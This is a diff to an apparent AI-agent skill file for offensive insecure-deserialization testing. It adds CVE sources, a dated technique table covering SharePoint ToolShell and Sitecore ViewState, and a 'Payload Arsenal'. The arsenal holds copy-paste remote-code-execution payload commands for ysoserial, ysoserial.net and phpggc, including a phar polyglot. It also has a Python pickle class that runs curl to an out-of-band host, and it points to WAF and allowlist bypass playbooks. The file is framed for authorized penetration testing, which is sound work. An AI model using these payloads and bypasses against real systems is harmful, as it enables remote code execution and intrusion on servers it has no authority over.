@@ -1,7 +1,7 @@
 ---
 name: godmode-deserialization
 description: "Insecure deserialization / object injection for authorized web and API testing across Java (ysoserial gadget chains, JNDI sinks, Java 17+ restrictions), .NET (ysoserial.net, BinaryFormatter, ViewState + machineKey, Json.NET TypeNameHandling), PHP (POP chains, phpggc, phar:// without unserialize), Python (pickle/PyYAML/jsonpickle), Ruby (Marshal/YAML.load), and Node.js (node-serialize, funcster). Covers sink discovery, magic-byte/format fingerprinting, gadget-chain selection, OAST-based blind confirmation, and RCE paths. Load when you see serialized blobs (base64 rO0AB, AC ED 00 05, 0x7B TypeNameHandling, __VIEWSTATE, PK phar, pickle opcodes), a param reaching readObject/unserialize/pickle.loads/Marshal.load, or when triaging suspected CWE-502."
-version: "1.0.0"
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API"
@@ -97,6 +97,21 @@ sources:
   - title: "PayloadsAllTheThings — Insecure Deserialization"
     url: "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Deserialization"
     kind: research
+  - title: "NVD — CVE-2025-53771 (SharePoint ToolShell auth-bypass, chained with 53770)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-53771"
+    date: "2025-07"
+    kind: cve
+  - title: "Google Cloud / Mandiant — Hunting Deserialization Exploits"
+    url: "https://cloud.google.com/blog/topics/threat-intelligence/hunting-deserialization-exploits"
+    date: "2025"
+    kind: research
+  - title: "USENIX Security 2025 — Precise and Effective Gadget Chain Mining through Deserialization-Guided Call Graph Construction"
+    url: "https://www.usenix.org/conference/usenixsecurity25/presentation/zhang-yiheng"
+    date: "2025-08"
+    kind: research
+  - title: "marshalsec — JNDI/RMI/LDAP reference servers for deserialization chains"
+    url: "https://github.com/mbechler/marshalsec"
+    kind: tool
 ---
 
 # Insecure Deserialization — Offensive Testing Methodology
@@ -300,16 +315,45 @@ Keep this table dated and sourced; verify every CVE against the vendor advisory 
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
-| 2025-07 | **ViewState deserialization RCE** (CVE-2025-53770, "ToolShell") — forge `__VIEWSTATE` after leaking IIS/ASP.NET machine keys via dropped ASPX | On-prem SharePoint Server | Actively exploited; chain uses ysoserial.net once keys known — NVD, SANS ISC |
+| 2025-07 | **ViewState deserialization RCE** (CVE-2025-53770, "ToolShell") — forge `__VIEWSTATE` after leaking IIS/ASP.NET machine keys via dropped ASPX | On-prem SharePoint Server | Actively exploited; patch-bypass of CVE-2025-49704/49706; chain uses ysoserial.net once keys known — NVD, SANS ISC, Mandiant |
+| 2025-07 | **ToolShell auth-bypass** (CVE-2025-53771) — spoof `Referer` to `/_layouts/SignOut.aspx` to reach `ToolPane.aspx` unauthenticated, then drop a key-leaker ASPX | On-prem SharePoint Server | Chained with 53770 for unauth RCE; the pair are patch-bypass variants of the July-8 chain — NVD, Rapid7/Trellix |
 | 2025-09 | **ViewState zero-day** (CVE-2025-53690) — exploited via a *publicly known / sample* machineKey left in config | Sitecore XP/XM | SonicWall advisory; rotate keys, remove sample configs |
+| 2025-08 | **Automated gadget-chain mining (FLASH)** — deserialization-guided call-graph construction finds new, deeper Java chains than manual auditing | Any JVM app with a serialization sink | USENIX Security 2025 (Zhang et al.) — the gadget surface keeps growing; patching one lib ≠ safe |
 | 2024-12 | **Java 17+ gadget survival** — `CommonsBeanutils1` broken by default under Java 17; most ysoserial sinks funnel through a few `Runtime.exec`/template sinks still reachable | Modern JVM apps | OWASP Stuttgart 2024 talk — pick chains that survive module/reflection restrictions |
 | 2024 | **GHunter universal runtime gadgets** — prototype-pollution-adjacent gadgets shipped in Node.js runtime (CVE-2023-31414 noted from incorrect prior fix) | Node.js runtime | arXiv 2407.10812 — see `godmode-prototype-pollution` |
-| ongoing | **ML pickle supply chain** — malicious `.pkl`/`.pt`/`.joblib` executes on `load()`; model hubs are a live delivery channel | Python ML pipelines | treat any model load of untrusted files as RCE |
+| ongoing | **ML pickle supply chain** — malicious `.pkl`/`.pt`/`.joblib`/`.h5` executes on `load()`; model hubs are a live delivery channel | Python ML pipelines | treat any model load of untrusted files as RCE; `picklescan`/`fickling` to triage |
 | ongoing | **phar:// polyglots** — Phar metadata deserialized by filesystem functions, delivered as image uploads | PHP apps with `phar://` reachable | Sam Thomas, BH 2018; pair with `godmode-file-upload` |
 
 ---
 
+## Payload Arsenal
+
+The generators above cover the common path. The **full, copy-paste arsenal** — the Java ysoserial chain-selection matrix (which chain survives which JDK/lib version), JNDI/LDAP/RMI rogue-server recipes, the .NET formatter×gadget grid and ViewState forging command, phpggc chain picks per framework + phar polyglot delivery, Python pickle/PyYAML/jsonpickle/ML-model payloads, Ruby universal gadgets, Node node-serialize/funcster, and OAST-only safe probes per language — is in [`arsenal.md`](arsenal.md) in this skill folder. Load it to pick a chain for the exact detected stack.
+
+High-signal selection:
+
+```bash
+# Java — safe probe first (DNS only, no RCE), then a surviving chain
+java -jar ysoserial.jar URLDNS "http://<id>.oast.site" | base64 -w0
+java -jar ysoserial.jar CommonsCollections6 'nslookup <id>.oast.site' | base64 -w0
+java -jar ysoserial.jar CommonsCollections6 'id' | gzip | base64 -w0     # gzip+b64 transport
+# .NET — BinaryFormatter / Json.NET / ViewState
+ysoserial.exe -f BinaryFormatter -g TypeConfuseDelegate -c "nslookup <id>.oast.site" -o base64
+ysoserial.exe -f Json.Net -g ObjectDataProvider -c "nslookup <id>.oast.site" -o raw
+# PHP — framework POP chain + phar polyglot delivery
+phpggc Monolog/RCE1 system 'nslookup <id>.oast.site' -b
+phpggc --phar phar -o evil.phar -pj jpeg Monolog/RCE1 system id
+```
+```python
+import pickle,base64,os                                  # Python pickle RCE
+class E:
+    def __reduce__(self): return (os.system,("curl http://<id>.oast.site",))
+print(base64.b64encode(pickle.dumps(E())).decode())
+```
+
 ## WAF / Filter / Defense Bypass
+
+Each bypass is tied to the defense it defeats; the **full Bypass Playbook** — encoding/compression layering, signature-byte evasion per format, ViewState MAC/encryption blind spots, classname-allowlist (ObjectInputFilter/JEP290 / Json.NET `SerializationBinder`) bypass via permitted gadget classes, phar:// sidestep of `unserialize` rules, and JNDI codebase-restriction workarounds — is in [`bypasses.md`](bypasses.md).
 
 ```text
 # Encoding layers — match the transport the app decodes:
@@ -383,4 +427,8 @@ phpggc Monolog/RCE1 system 'nslookup <id>.oast.site' -b
 - Sam Thomas — phar:// deserialization (BH 2018) — https://i.blackhat.com/us-18/Thu-August-9/us-18-Thomas-Its-A-PHP-Unserialization-Vulnerability-Jim-But-Not-As-We-Know-It.pdf
 - OWASP Stuttgart — Deserialization in recent Java versions (2024) — https://owasp.org/www-chapter-stuttgart/assets/slides/2024-12-10_Exploiting_deserialization_vulnerabilities_in_recent_Java_versions.pdf
 - SANS ISC — Stealing Machine Keys / ViewState (2025) — https://isc.sans.edu/diary/32174 ; CVE-2025-53770 — https://nvd.nist.gov/vuln/detail/CVE-2025-53770 ; CVE-2025-53690 (Sitecore) — https://www.sonicwall.com/blog/critical-viewstate-deserialization-zero-day-in-sitecore-cve-2025-53690
+- Mandiant / Google Cloud — Hunting Deserialization Exploits — https://cloud.google.com/blog/topics/threat-intelligence/hunting-deserialization-exploits
+- USENIX Security 2025 — gadget-chain mining (FLASH) — https://www.usenix.org/conference/usenixsecurity25/presentation/zhang-yiheng ; marshalsec — https://github.com/mbechler/marshalsec
+- CVEs — CVE-2025-53770 / CVE-2025-53771 (SharePoint ToolShell), CVE-2025-53690 (Sitecore ViewState) — see NVD / vendor advisories
 - HackTricks — Deserialization — https://book.hacktricks.xyz/pentesting-web/deserialization ; PayloadsAllTheThings — Insecure Deserialization — https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Deserialization
+- Companion files in this folder: [`arsenal.md`](arsenal.md), [`bypasses.md`](bypasses.md)
